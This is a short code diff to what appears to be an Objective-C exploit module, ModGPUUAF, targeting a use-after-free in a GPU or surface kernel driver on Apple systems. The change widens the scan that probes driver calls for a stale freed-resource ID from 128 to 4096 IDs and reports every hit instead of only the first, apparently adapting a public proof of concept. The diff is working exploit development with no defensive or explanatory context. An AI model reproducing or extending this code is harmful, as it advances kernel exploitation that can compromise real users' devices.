@@ -3776,17 +3776,19 @@ NSString *ModGPUUAF(void) {
         gpu_abort_armed = 0;
         CFRelease(surf);
 
-        // scan for the stale ID
-        for (uint32_t id = 1; id <= 128; id++) {
+        // scan for the stale ID.  The public PoC scans 1..128, but resource IDs are
+        // not guaranteed to start low on every build, so the range is widened and
+        // every non-baseline answer is reported rather than only the first.
+        for (uint32_t id = 1; id <= 4096; id++) {
             kern_return_t kr = t2(conn, 3, id, 0);
             if (kr != (kern_return_t)0xe00002c2) {
                 jpegUAFFlog([NSString stringWithFormat:
-                            @"[uaf] stale_id=%u kr=%#x", id, kr]);
-                [out appendFormat:@"  *** STALE ID %u -> kr=%#x ***\n", id, kr];
-                stale = id;
-                break;
+                            @"[uaf] id=%u kr=%#x", id, kr]);
+                [out appendFormat:@"  id %u -> kr=%#x\n", id, kr];
+                if (!stale) stale = id;
             }
         }
+        [out appendFormat:@"  scan 1..4096 done\n"];
     }
 
     // scan for the stale ID
